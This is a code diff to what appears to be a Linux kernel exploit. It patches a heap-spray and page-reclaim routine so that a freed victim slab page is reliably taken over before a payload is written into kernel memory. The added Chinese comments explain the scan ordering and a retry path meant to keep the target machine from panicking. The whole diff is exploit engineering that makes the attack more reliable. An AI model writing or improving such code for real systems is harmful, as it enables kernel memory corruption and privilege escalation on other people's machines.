@@ -1539,16 +1539,23 @@ static void run_plant(unsigned long long target, int tag, int mode,
 
             if (m <= 0)
                 continue;
-            if (scan_page_alloc_ours(raw, (size_t)m, slab_pfn))
-            {
-                hit = 1;
-            }
-            else if (!free_seen &&
-                     scan_page_free(raw, (size_t)m, slab_pfn))
+            /*
+             * 先看释放、再看分配。
+             *
+             * 原来写成 if (alloc) hit=1; else if (free) free_seen=1; —— 同一批
+             * 数据里 free 记录通常排在 alloc 之前，但因为 alloc 分支先判，
+             * 只要命中了 alloc 就再也不会回来看 free，于是 free_seen 永远是
+             * 0，后面那道「必须有 free_seen」的判据会把本来成功的一次也判成
+             * 失败。顺序反过来就没有这个问题：先确认页确实被释放过，再确认
+             * 它落到了我们的 spray 线程手里。
+             */
+            if (!free_seen && scan_page_free(raw, (size_t)m, slab_pfn))
             {
                 free_seen = 1;
                 atomic_store(&g_burst2, 1);
             }
+            if (scan_page_alloc_ours(raw, (size_t)m, slab_pfn))
+                hit = 1;
         }
         if (!hit)
             usleep(50);
@@ -1564,11 +1571,33 @@ static void run_plant(unsigned long long target, int tag, int mode,
         if (m > 0 && scan_page_alloc_ours(raw, (size_t)m, slab_pfn))
             hit = 1;
     }
-    logf("[+] plant%d free_seen=%d burst hit=%d after %ldms\n",
-         tag, free_seen, hit, now_ms() - t1);
+    logf("[+] plant%d free_seen=%d burst hit=%d after %ldms "
+         "victim_pfn=%#llx victim_V=%#llx\n",
+         tag, free_seen, hit, now_ms() - t1, slab_pfn, V);
     if (!hit)
     {
         logf("[-] plant%d burst missed; holding zombie, retryable\n", tag);
+        g_held++;
+        res->retry = 1;
+        free(payload);
+        return;
+    }
+    /*
+     * hit 而没有 free_seen 不能算成功。
+     *
+     * hit 只说明某个 spray 线程分配到了同一个 pfn；它并不证明那个 pfn 就是
+     * 我们等着的 victim slab —— 目标页没进过 buddy（free_seen=0）时，同一
+     * pfn 被别的路径重新分配也会让 scan_page_alloc_ours 命中。此时 V 指向
+     * 的不是我们回收到的页，payload 写进去的 parent/target 落点就是未知
+     * 内存；实测在 PANIC_ON_OOPS=y 的机器上直接 panic 重启。
+     *
+     * 真正的判据是「这个页被释放过，且释放后落到了我们的 spray」。
+     * 缺一半就重抽，宁可重试也不要写坏内核。
+     */
+    if (!free_seen)
+    {
+        logf("[-] plant%d hit without free_seen; page identity unproven, "
+             "holding zombie, retryable\n", tag);
         g_held++;
         res->retry = 1;
         free(payload);
